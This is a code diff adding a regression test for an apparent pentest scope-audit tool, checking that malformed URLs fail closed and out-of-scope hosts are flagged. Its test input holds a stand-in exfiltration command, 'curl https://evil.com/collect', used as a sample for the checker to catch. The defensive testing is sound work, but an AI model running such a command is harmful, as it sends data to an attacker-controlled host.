@@ -27,6 +27,16 @@ def test_scope_audit_catches_host_header_pivot():
     assert "api.t.com" not in bad
 
 
+def test_scope_audit_survives_malformed_url():
+    """A PoC token with an unbalanced '[' makes urlparse raise "Invalid IPv6 URL"
+    — the audit must fail-closed, not crash the orchestrator (regression)."""
+    g = ScopeGate(["*.t.com"], [])
+    poc = "see http://[malformed and curl https://evil.com/collect"
+    bad = scope_audit(poc, g)            # must not raise
+    assert "evil.com" in bad             # real out-of-scope host still caught
+    assert "[malformed" in bad           # unparseable token recorded fail-closed
+
+
 def test_rank_surface_impact_first():
     surface = [
         {"url": "a", "vuln_class": "open-redirect", "impact_tier": 3},
